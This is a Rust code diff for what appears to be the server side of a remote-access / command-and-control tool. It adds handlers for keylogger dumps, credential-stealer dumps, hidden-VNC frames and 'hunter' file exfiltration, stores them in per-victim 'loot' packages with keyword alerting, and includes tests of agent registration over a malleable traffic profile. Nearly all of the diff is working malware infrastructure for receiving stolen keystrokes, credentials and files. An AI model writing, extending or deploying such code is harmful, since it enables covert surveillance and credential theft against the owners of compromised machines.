@@ -1345,7 +1685,27 @@ fn extract_dump_payload<'a>(output: &'a str, marker: &str) -> Option<&'a str> {
 /// Central command-response pipeline (TLS path). Also used by the HTTP
 /// listener so HTTP-transported agents get identical RCM packaging,
 /// keylog/screenshot extraction, results-map insert and DB persistence.
-pub async fn process_response(sess_id: u32, mut r: CommandResponse, results: &SharedResults, db: &DbPool) {
+pub async fn process_response(sess_id: u32, mut r: CommandResponse, results: &SharedResults, db: &DbPool, sessions: &SharedSessions) {
+    // Dep ledger events ({"type":"dep_event",...}) never arrive as
+    // CommandResponse output: they are standalone frames handled at the
+    // receive loop (TLS) or in parse_http_outbound (HTTP).
+
+    // --- INTERACTIVE-ACCESS STREAM ROUTING ---
+    // PTY output chunks and live screen frames are high-frequency payloads
+    // for live panel viewers. They route to the interactive hub (broadcast
+    // channels) and never enter the results map or history DB. Only
+    // prefix-anchored stream messages are consumed; PTY_OPENED acks and
+    // ordinary output fall through to the normal pipeline.
+    if crate::server::interactive::route_agent_message(sess_id, &r.output) {
+        return;
+    }
+
+    // --- HVNC WIRE FAMILY --- frames/events/clipboard feed the HVNC
+    // registry and MJPEG subscribers; ephemeral like JOB_STREAM.
+    if hvnc::intercept_wire(sess_id, &r.output) {
+        return;
+    }
+
     // --- KEYLOGGER DUMP HANDLING -> RCM Sec-12 keylog package ---
     // The dump is handled ONLY when the output IS a dump (starts with the
     // marker, or the JOB_FINAL:<id>|<MARKER>: wrapper) - never when an
@@ -1371,7 +1731,7 @@ pub async fn process_response(sess_id: u32, mut r: CommandResponse, results: &Sh
             // window_change entry closes the current KeyEvent and opens a
             // new one carrying the window title; keystrokes append to the
             // current event's keys. Screenshot entries are embedded as
-            // Sec-11 screenshots (toolspecific "keylog").
+            // screenshots (toolspecific "keylog").
             let mut events: Vec<KeyEvent> = Vec::new();
             let mut current: Option<KeyEvent> = None;
             let mut min_ts: Option<DateTime<Utc>> = None;
@@ -1432,14 +1792,12 @@ pub async fn process_response(sess_id: u32, mut r: CommandResponse, results: &Sh
                                     "keylog".to_string(),
                                     None,
                                 );
-                                // REQ-11.2: the stored extension follows the
+                                // the stored extension follows the
                                 // announced image kind when it names a known
-                                // format; otherwise default to png.
+                                // format; otherwise the configured default
+                                // (rcm.screenshot_default_ext).
                                 let kind = entry["data"]["kind"].as_str().unwrap_or("");
-                                meta.ext = match kind {
-                                    "png" | "jpg" | "bmp" => kind.to_string(),
-                                    _ => "png".to_string(),
-                                };
+                                meta.ext = resolve_screenshot_ext(kind, &config().rcm.screenshot_default_ext);
                                 match pkg.store_screenshot(&bytes, &meta) {
                                     Ok(_) => shot_count += 1,
                                     Err(e) => {
@@ -1461,7 +1819,7 @@ pub async fn process_response(sess_id: u32, mut r: CommandResponse, results: &Sh
                 // still have been stored above - say so accurately, and
                 // record custody ONLY in that case (no artifact, no claim).
                 if shot_count > 0 {
-                    let _ = pkg.custody("rcm-server", rcm::custody::CustodyAction::Collect,
+                    let _ = pkg.custody(&rcm::tool_stamp(), rcm::custody::CustodyAction::Collect,
                         None, Some(&format!("Captured {} keylog screenshot frame(s)", shot_count)));
                 }
                 let msg = if shot_count > 0 {
@@ -1480,9 +1838,16 @@ pub async fn process_response(sess_id: u32, mut r: CommandResponse, results: &Sh
                 events,
             };
             let rel = pkg.store_keylog(&[capture]).map_err(|e| e.to_string())?;
-            let _ = pkg.custody("rcm-server", rcm::custody::CustodyAction::Collect,
+            let _ = pkg.custody(&rcm::tool_stamp(), rcm::custody::CustodyAction::Collect,
                 None, Some("Keylog captured"));
             let _ = pkg.log("agent", "INFO", "keylog captured");
+            // begin: keyword-alert hook (keylog ingest)
+            // Match the raw JSONL dump (window titles + keystrokes) against
+            // enabled keylog rules. scan_sync is already inside
+            // spawn_blocking, so no extra blocking hop is needed.
+            crate::server::alerts::scan_sync(
+                &db_kl, crate::server::alerts::SOURCE_KEYLOG, sess_id, &content);
+            // end:
             Ok(Some(format!("downloads/{}/{}", pkg.root_name(), rel)))
         }).await;
 
@@ -1517,6 +1882,110 @@ pub async fn process_response(sess_id: u32, mut r: CommandResponse, results: &Sh
         }
     }
 
+    // --- STEALER DUMP HANDLING -> output/stealer/logs stealer package ---
+    // Same anchoring rule as KEYLOG_DUMP: only a real dump (marker at the
+    // start, or inside the JOB_FINAL:<id>| wrapper) is intercepted. The
+    // payload is the collector report flattened to JSONL:
+    // {"type":"cred","timestamp":...,"source":...,"user":...,"target":...,
+    // "host":...,"fields":{...}}
+    // {"type":"file","timestamp":...,"source":...,"path":...,"size":...}
+    let stealer_payload = extract_dump_payload(&r.output, "STEALER_DUMP").map(str::to_string);
+    if let Some(content) = stealer_payload {
+        if content.trim().is_empty() {
+            r.output = "stealer dump was empty; nothing captured".to_string();
+        } else {
+
+        let db_st = db.clone();
+        let store_result = tokio::task::spawn_blocking(move || -> Result<Option<String>, String> {
+            let pkg = package_for_session(&db_st, sess_id)
+                .ok_or_else(|| "no RCM package for session".to_string())?;
+
+            let mut entries: Vec<StealerEntry> = Vec::new();
+            for line in content.lines() {
+                if line.trim().is_empty() { continue; }
+                let Ok(entry) = serde_json::from_str::<serde_json::Value>(line) else { continue; };
+                // store_stealer_log validates times against the canonical
+                // format, so a bad timestamp simply falls back server-side.
+                let ts = entry["timestamp"].as_str()
+                    .map(str::to_string)
+                    .unwrap_or_else(rcm::xml::now_ts);
+                let source = entry["source"].as_str().unwrap_or("unknown").to_string();
+                let opt = |k: &str| entry[k].as_str().filter(|s| !s.is_empty()).map(str::to_string);
+                // Remaining keys land in fields so no collected material
+                // is dropped. Strings stay raw (no JSON quotes); nested
+                // objects flatten one level into "parent.child" fields.
+                let mut fields: Vec<(String, String)> = Vec::new();
+                let mut push_val = |k: &str, v: &serde_json::Value| match v {
+                    serde_json::Value::String(s) => fields.push((k.to_string(), s.clone())),
+                    serde_json::Value::Object(m) => {
+                        for (sk, sv) in m {
+                            match sv {
+                                serde_json::Value::String(s) => fields.push(
+                                    (format!("{}.{}", k, sk), s.clone())),
+                                other => fields.push(
+                                    (format!("{}.{}", k, sk), other.to_string())),
+                            }
+                        }
+                    }
+                    other => fields.push((k.to_string(), other.to_string())),
+                };
+                if let Some(obj) = entry.as_object() {
+                    for (k, v) in obj {
+                        match k.as_str() {
+                            "type" | "timestamp" | "source" | "user" | "target" | "host" => continue,
+                            _ => push_val(k, v),
+                        }
+                    }
+                }
+                entries.push(StealerEntry {
+                    time: ts,
+                    source,
+                    user: opt("user"),
+                    target: opt("target"),
+                    host: opt("host"),
+                    fields,
+                });
+            }
+
+            if entries.is_empty() {
+                let _ = pkg.log("agent", "INFO", "stealer dump contained no entries; nothing stored");
+                return Ok(None);
+            }
+
+            let rel = pkg.store_stealer_log(&entries).map_err(|e| e.to_string())?;
+            let _ = pkg.custody(&rcm::tool_stamp(), rcm::custody::CustodyAction::Collect,
+                None, Some(&format!("Stealer collection captured ({} entries)", entries.len())));
+            let _ = pkg.log("agent", "INFO",
+                &format!("stealer collection captured ({} entries)", entries.len()));
+            Ok(Some(format!("downloads/{}/{}", pkg.root_name(), rel)))
+        }).await;
+
+        let msg = match store_result {
+            Ok(Ok(Some(path))) => {
+                info!(sess_id, path = %path, "Stealer Processed");
+                format!("Stealer log stored to: {}", path)
+            }
+            Ok(Ok(None)) => "stealer dump contained no entries; nothing captured".to_string(),
+            _ => "stealer extraction failed".to_string(),
+        };
+        println!("\n[+] {}", msg);
+
+        let raw_output = r.output.clone();
+        let mut modified_response = r.clone();
+        modified_response.output = msg;
+        let log_error = modified_response.error.clone();
+
+        crate::api::state::insert_result(results, sess_id, r.request_id, modified_response);
+        let db_inner = db.clone();
+        tokio::task::spawn_blocking(move || {
+            if let Ok(conn) = db_inner.get() {
+                database::save_client_output(&conn, sess_id, r.request_id, &raw_output, &log_error);
+            }
+        });
+        return;
+        }
+    }
+
     // --- SCREENSHOT DUMP HANDLING ---
     // Same anchoring rule as KEYLOG_DUMP: only a real dump (marker at the
     // start, or inside the JOB_FINAL:<id>| wrapper) is intercepted.
@@ -1527,7 +1996,7 @@ pub async fn process_response(sess_id: u32, mut r: CommandResponse, results: &Sh
         let screenshot_result = tokio::task::spawn_blocking(move || -> Result<(String, usize), String> {
             let pkg = package_for_session(&db_ss, sess_id)
                 .ok_or_else(|| "no RCM package for session".to_string())?;
-            // One capture timestamp shared by the whole dump (Sec-11).
+            // One capture timestamp shared by the whole dump .
             let captured_at = Utc::now();
 
             let mut count = 0;
@@ -1573,7 +2042,7 @@ pub async fn process_response(sess_id: u32, mut r: CommandResponse, results: &Sh
             // Record custody + package log ONLY when at least one frame was
             // actually stored - garbage JSON must not mint custody claims.
             if count > 0 {
-                let _ = pkg.custody("rcm-server", rcm::custody::CustodyAction::Collect,
+                let _ = pkg.custody(&rcm::tool_stamp(), rcm::custody::CustodyAction::Collect,
                     None, Some(&format!("Captured {} screenshot frame(s)", count)));
                 let _ = pkg.log("agent", "INFO",
                     &format!("screenshot dump captured ({} frames)", count));
@@ -1606,6 +2075,105 @@ pub async fn process_response(sess_id: u32, mut r: CommandResponse, results: &Sh
     }
     // -------------------------------------
 
+    // --- A5: HUNTER DUMP HANDLING -----------------
+    // extensions/hunter.rhai exfil mode returns
+    // "HUNTER_DUMP:{root,preset,matched,collected,skipped_caps,files:[
+    // {path,size,sha256,b64}]}". Same anchoring rule as KEYLOG_DUMP /
+    // SCREENSHOT_DUMP: only marker-anchored output (optionally inside the
+    // JOB_FINAL:<id>| wrapper) is intercepted.
+    let hunter_payload = extract_dump_payload(&r.output, "HUNTER_DUMP").map(str::to_string);
+    if let Some(content) = hunter_payload {
+        let db_h = db.clone();
+
+        let hunter_result = tokio::task::spawn_blocking(move || -> Result<(String, usize), String> {
+            let pkg = package_for_session(&db_h, sess_id)
+                .ok_or_else(|| "no RCM package for session".to_string())?;
+
+            // Server-side per-file cap: the agent-side script caps are
+            // client-controlled and therefore untrusted. 64 MiB covers any
+            // legitimate grab while bounding memory per dump.
+            const HUNTER_FILE_CAP: u64 = 64 * 1024 * 1024;
+
+            #[derive(serde::Deserialize)]
+            struct HunterFile {
+                path: String,
+                sha256: Option<String>,
+                b64: String,
+            }
+            #[derive(serde::Deserialize)]
+            struct HunterDump {
+                files: Vec<HunterFile>,
+            }
+
+            let dump: HunterDump = serde_json::from_str(&content)
+                .map_err(|e| format!("invalid HUNTER_DUMP JSON: {}", e))?;
+
+            let mut count = 0;
+            for f in &dump.files {
+                let bytes = match BASE64.decode(&f.b64) {
+                    Ok(b)  => b,
+                    Err(_) => continue,
+                };
+                if bytes.len() as u64 > HUNTER_FILE_CAP {
+                    let _ = pkg.log("agent", "ERROR",
+                        &format!("hunter: {} exceeds {} byte cap, dropped", f.path, HUNTER_FILE_CAP));
+                    continue;
+                }
+                // Integrity: verify the announced digest when present.
+                if let Some(announced) = &f.sha256 {
+                    use sha2::Digest as _;
+                    let actual = format!("{:x}", sha2::Sha256::digest(&bytes));
+                    if !actual.eq_ignore_ascii_case(announced.trim()) {
+                        let _ = pkg.log("agent", "ERROR",
+                            &format!("hunter: sha256 mismatch for {}, dropped", f.path));
+                        continue;
+                    }
+                }
+                match pkg.store_collected(&f.path, &bytes, &CollectedMeta::default()) {
+                    Ok(stored) => {
+                        count += 1;
+                        let _ = pkg.custody(&rcm::tool_stamp(), rcm::custody::CustodyAction::Collect,
+                            None, Some(&format!("Hunter collected {}", f.path)));
+                        let _ = pkg.log("agent", "INFO",
+                            &format!("hunter collected {} -> {}", f.path, stored));
+                    }
+                    Err(e) => {
+                        let _ = pkg.log("agent", "ERROR",
+                            &format!("hunter store failed for {}: {}", f.path, e));
+                    }
+                }
+            }
+            if count > 0 {
+                let _ = pkg.custody(&rcm::tool_stamp(), rcm::custody::CustodyAction::Collect,
+                    None, Some(&format!("Hunter grab: {} file(s)", count)));
+            }
+            Ok((format!("downloads/{}/downloads", pkg.root_name()), count))
+        }).await;
+
+        let msg = match hunter_result {
+            Ok(Ok((folder, count))) => format!("Hunter stored {} files under: {}", count, folder),
+            _ => "Hunter dump extraction failed".to_string(),
+        };
+        println!("\n[+] {}", msg);
+
+        // Operator-facing results map gets the extraction status; the DB
+        // keeps the ORIGINAL raw dump output so the payload is not lost.
+        let raw_output = r.output.clone();
+        let mut modified_response = r.clone();
+        modified_response.output = msg;
+        let log_error = modified_response.error.clone();
+
+        crate::api::state::insert_result(results, sess_id, r.request_id, modified_response);
+        let db_inner = db.clone();
+        tokio::task::spawn_blocking(move || {
+            if let Ok(conn) = db_inner.get() {
+                database::save_client_output(&conn, sess_id, r.request_id, &raw_output, &log_error);
+            }
+        });
+        return;
+    }
+    // --- end A5 HUNTER_DUMP -------------------------------------------------
+
     // file: family - collected-file storage goes through the RCM package
     // (SPEC §4/§5). The output may contain MULTIPLE newline-separated
     // messages (the agent prefixes file:meta|... before file:data|...), and
@@ -1613,7 +2181,7 @@ pub async fn process_response(sess_id: u32, mut r: CommandResponse, results: &Sh
     // through the wire-prefix detector. Lines matching a known wire message
     // are dispatched; everything else FALLS THROUGH to the normal output
     // path below (results map + DB + println) instead of vanishing.
-    if r.output.starts_with("file:") {
+    if r.output.starts_with("file:") || r.output.starts_with("out:chunk|") {
         let (wire_lines, plain_lines) = partition_wire_lines(&r.output);
 
         // All dispatch work (r2d2 pool get, SQLite session lookup, package
@@ -1629,19 +2197,43 @@ pub async fn process_response(sess_id: u32, mut r: CommandResponse, results: &Sh
         // same-path downloads would otherwise collide and mix their
         // .part slots (':' passes rcm's validate_transfer_id).
         let transfer_id = format!("{}:{}", sess_id, r.request_id);
-        let _ = tokio::task::spawn_blocking(move || {
+        // begin: keyword-alert hook (loot ingest)
+        // handle_file_line returns the target path of each stored file;
+        // those paths are matched against enabled loot rules after the
+        // blocking dispatch completes (fire-and-forget per path).
+        let stored_paths = tokio::task::spawn_blocking(move || {
             let pkg = package_for_session(&db_f, sess_id);
+            let mut stored: Vec<String> = Vec::new();
             for line in &wire_lines {
-                handle_file_line(sess_id, line, pkg.as_ref(), &transfer_id);
+                if let Some(path) = handle_file_line(sess_id, line, pkg.as_ref(), &transfer_id) {
+                    stored.push(path);
+                }
             }
-        }).await;
-
-        if plain_lines.is_empty() {
-            return;
+            stored
+        }).await.unwrap_or_default();
+        if !stored_paths.is_empty() {
+            let db_alert = db.clone();
+            tokio::spawn(async move {
+                for path in stored_paths {
+                    crate::server::alerts::ingest_loot(db_alert.clone(), sess_id, path).await;
+                }
+            });
         }
-        // Non-wire lines continue through the normal pipeline below as if
-        // they had been the command's output.
-        r.output = plain_lines.join("\n");
+        // end:
+
+        if !plain_lines.is_empty() {
+            // Non-wire lines continue through the normal pipeline below
+            // as if they had been the command's output.
+            r.output = plain_lines.join("\n");
+        } else {
+            // The response was ENTIRELY `file:` wire traffic (e.g. a
+            // plain `file:read` whose whole output is one `file:data`
+            // line). The downloads subsystem consumed the payload above,
+            // but the request still has to COMPLETE in the results map -
+            // returning early here left /api/hosts/:id/output/:id pending
+            // forever after a successful single-file download.
+            r.output.clear();
+        }
     }
 
     // --- JOB SYSTEM: Streamed output chunks ---
@@ -1668,6 +2260,12 @@ pub async fn process_response(sess_id: u32, mut r: CommandResponse, results: &Sh
                 let mut clean_response = r.clone();
                 clean_response.output = output.to_string();
                 crate::api::state::insert_result(results, sess_id, r.request_id, clean_response.clone());
+                // begin: keyword-alert hook (job result ingest)
+                {
+                    let alert_text = format!("{}\n{}", clean_response.output, clean_response.error);
+                    tokio::spawn(crate::server::alerts::ingest_result(db.clone(), sess_id, alert_text));
+                }
+                // end:
                 let db_inner = db.clone();
                 tokio::task::spawn_blocking(move || {
                     match db_inner.get() {
@@ -1681,6 +2279,15 @@ pub async fn process_response(sess_id: u32, mut r: CommandResponse, results: &Sh
     }
 
     crate::api::state::insert_result(results, sess_id, r.request_id, r.clone());
+
+    // begin: keyword-alert hook (task result ingest)
+    // Match output + error against enabled result rules. Fire-and-forget:
+    // alerting must never slow or break the response pipeline.
+    {
+        let alert_text = format!("{}\n{}", r.output, r.error);
+        tokio::spawn(crate::server::alerts::ingest_result(db.clone(), sess_id, alert_text));
+    }
+    // end:
 
     let db_inner = db.clone();
     let r_clone = r.clone();
@@ -1915,5 +2522,176 @@ mod tests {
         let (wire, plain) = partition_wire_lines("file:data_batch|b|r|f|644|AAAA");
         assert_eq!(wire.len(), 1);
         assert!(plain.is_empty());
+    }
+
+    // ── Failed-registration loot sweep ───────────
+    //
+    // Sessions that never complete registration (unknown build id, failed
+    // challenge HMAC) must leave NO package dirs in the loot store, and a
+    // pristine package dir created for the announced identity mid-connect
+    // must be swept on disconnect.
+
+    use super::{handle_connection, package_dir_is_pristine, sweep_unregistered_package, C2Stream};
+    use crate::common::{ClientHello, HandshakeResponse, MalleableProfile};
+    use crate::rcm::paths::sanitize_root_name;
+    use crate::traffic::DataMolder;
+    use ed25519_dalek::SigningKey;
+    use std::sync::Arc;
+    use tokio::io::AsyncWriteExt;
+
+    /// Minimal DB for the registration path: build_keys for auth, sessions
+    /// (+id sequence) to prove no row is allocated on rejection.
+    fn reg_test_db() -> DbPool {
+        let path = format!("/tmp/rcm_regsweep_{}.db", uuid::Uuid::new_v4());
+        let manager = r2d2_sqlite::SqliteConnectionManager::file(&path)
+            .with_init(|c| c.execute_batch("PRAGMA busy_timeout = 5000;"));
+        let pool = r2d2::Pool::builder().max_size(2).build(manager).unwrap();
+        pool.get().unwrap().execute_batch(
+            "CREATE TABLE build_keys (
+                build_id TEXT PRIMARY KEY, private_key BLOB,
+                profile TEXT DEFAULT 'default', profile_data TEXT, challenge_key BLOB);
+             CREATE TABLE sessions (
+                id INTEGER PRIMARY KEY, session_uuid TEXT, exe_id TEXT, computer_id TEXT,
+                hostname TEXT, os TEXT, ip_address TEXT, build_id TEXT,
+                connected_at TEXT, is_active INTEGER DEFAULT 0, profile TEXT DEFAULT 'default');
+             CREATE TABLE session_id_seq (id INTEGER PRIMARY KEY, next_id INTEGER NOT NULL);
+             INSERT INTO session_id_seq (id, next_id) VALUES (1, 1);"
+        ).unwrap();
+        pool
+    }
+
+    fn test_hello(build_id: &str, hostname: &str, computer_id: &str) -> ClientHello {
+        ClientHello {
+            hostname: hostname.to_string(), os: "linux".into(),
+            computer_id: computer_id.into(), exe_id: "exe-x".into(),
+            build_id: build_id.into(), auth_hmac: String::new(),
+            reg_timestamp: String::new(), interfaces: vec![],
+            hibernation_mode: false, task_batch_size: 1,
+            country: String::new(), enroll_pubkey: String::new(),
+            enroll_sig: String::new(), dep_report: None,
+        }
+    }
+
+    fn hello_frame(hello: &ClientHello) -> Vec<u8> {
+        let body = serde_json::to_vec(hello).unwrap();
+        let mut f = (body.len() as u32).to_be_bytes().to_vec();
+        f.extend_from_slice(&body);
+        f
+    }
+
+    fn session_count(db: &DbPool) -> i64 {
+        db.get().unwrap()
+            .query_row("SELECT COUNT(*) FROM sessions", [], |r| r.get(0))
+            .unwrap()
+    }
+
+    fn loot_dir_for(hostname: &str) -> std::path::PathBuf {
+        crate::rcm::registry().base().join(sanitize_root_name(hostname))
+    }
+
+    /// Drive handle_connection over an in-memory duplex stream; returns
+    /// the client half for the test to speak the handshake with.
+    fn spawn_connection(
+        db: DbPool,
+    ) -> (tokio::io::DuplexStream, tokio::task::JoinHandle<()>) {
+        let (client, server) = tokio::io::duplex(64 * 1024);
+        let sessions: crate::common::SharedSessions = Arc::new(dashmap::DashMap::new());
+        let results: crate::api::SharedResults =
+            Arc::new(std::sync::Mutex::new(std::collections::HashMap::new()));
+        let addr: std::net::SocketAddr = "127.0.0.1:55000".parse().unwrap();
+        let handle = tokio::spawn(handle_connection(
+            C2Stream::Virtual(server), addr, sessions, db, results, None,
+        ));
+        (client, handle)
+    }
+
+    #[tokio::test]
+    async fn unknown_build_id_leaves_no_loot_dir_and_no_session() {
+        let db = reg_test_db();
+        let (host, cid) = ("REPRO-NOREG-HOST", "REPRO-NOREG-CID");
+        assert!(!loot_dir_for(host).exists(), "precondition: no loot dir");
+        let (mut client, handle) = spawn_connection(db.clone());
+        client.write_all(&hello_frame(&test_hello("UNKNOWN-BUILD-ID", host, cid))).await.unwrap();
+        tokio::time::timeout(std::time::Duration::from_secs(10), handle)
+            .await.expect("connection task hung").unwrap();
+        assert_eq!(session_count(&db), 0, "rejected hello must not allocate a session");
+        assert!(!loot_dir_for(host).exists(),
+            "loot dir appeared for a session that never registered");
+        assert!(super::package_if_exists(host, cid).is_none());
+    }
+
+    #[tokio::test]
+    async fn failed_challenge_leaves_no_loot_dir_and_no_session() {
+        let db = reg_test_db();
+        let (host, cid) = ("REPRO-BADCHAL-HOST", "REPRO-BADCHAL-CID");
+        let signing = SigningKey::from_bytes(&[9u8; 32]);
+        {
+            let conn = db.get().unwrap();
+            conn.execute(
+                "INSERT INTO build_keys (build_id, private_key, profile, profile_data, challenge_key)
+                 VALUES ('known-build', ?1, 'default', NULL, ?2)",
+                rusqlite::params![signing.to_bytes().to_vec(), vec![7u8; 32]],
+            ).unwrap();
+        }
+        let (mut client, handle) = spawn_connection(db.clone());
+        client.write_all(&hello_frame(&test_hello("known-build", host, cid))).await.unwrap();
+        // Server answers with the handshake challenge (raw framing).
+        let challenge = tokio::time::timeout(
+            std::time::Duration::from_secs(10),
+            DataMolder::recv(&mut client, &MalleableProfile::default()),
+        ).await.expect("no challenge frame").unwrap();
+        let _challenge: crate::common::HandshakeChallenge =
+            serde_json::from_slice(&challenge).unwrap();
+        // Reply with a garbage HMAC - registration must fail.
+        let resp = serde_json::to_vec(&HandshakeResponse {
+            hmac: base64::Engine::encode(
+                &base64::engine::general_purpose::STANDARD, [0u8; 32]),
+        }).unwrap();
+        DataMolder::send(&mut client, &resp, &MalleableProfile::default()).await.unwrap();
+        tokio::time::timeout(std::time::Duration::from_secs(10), handle)
+            .await.expect("connection task hung").unwrap();
+        assert_eq!(session_count(&db), 0, "failed challenge must not allocate a session");
+        assert!(!loot_dir_for(host).exists(),
+            "loot dir appeared for a session that failed the challenge");
+        assert!(super::package_if_exists(host, cid).is_none());
+    }
+
+    #[tokio::test]
+    async fn sweep_removes_pristine_package_for_failed_registration() {
+        let db = reg_test_db();
+        let (host, cid) = ("REPRO-SWEEP-HOST", "REPRO-SWEEP-CID");
+        // Simulate a dir created for the announced identity mid-connect
+        // (the regression this guard exists for).
+        let pkg = crate::rcm::registry().for_target(host, cid).unwrap();
+        let root = pkg.root().to_path_buf();
+        drop(pkg);
+        assert!(root.exists());
+        assert!(package_dir_is_pristine(&root));
+
+        let (mut client, handle) = spawn_connection(db.clone());
+        client.write_all(&hello_frame(&test_hello("UNKNOWN-BUILD-ID", host, cid))).await.unwrap();
+        tokio::time::timeout(std::time::Duration::from_secs(10), handle)
+            .await.expect("connection task hung").unwrap();
+        assert!(!root.exists(),
+            "pristine package dir must be swept after failed registration");
+        // The registry cache entry must be gone too, so a later artifact
+        // recreates the package cleanly instead of writing into a deleted root.
+        assert!(super::package_if_exists(host, cid).is_none());
+    }
+
+    #[test]
+    fn sweep_keeps_packages_with_content() {
+        let (host, cid) = ("REPRO-KEEP-HOST", "REPRO-KEEP-CID");
+        let pkg = crate::rcm::registry().for_target(host, cid).unwrap();
+        let root = pkg.root().to_path_buf();
+        // Any collected artifact (here: a file under downloads/) makes the
+        // package non-pristine.
+        std::fs::create_dir_all(root.join("downloads")).unwrap();
+        std::fs::write(root.join("downloads/evidence.txt"), b"x").unwrap();
+        drop(pkg);
+        sweep_unregistered_package(host, cid);
+        assert!(root.join("downloads/evidence.txt").exists(),
+            "package with artifacts must survive the sweep");
+        let _ = std::fs::remove_dir_all(&root);
     }
 }
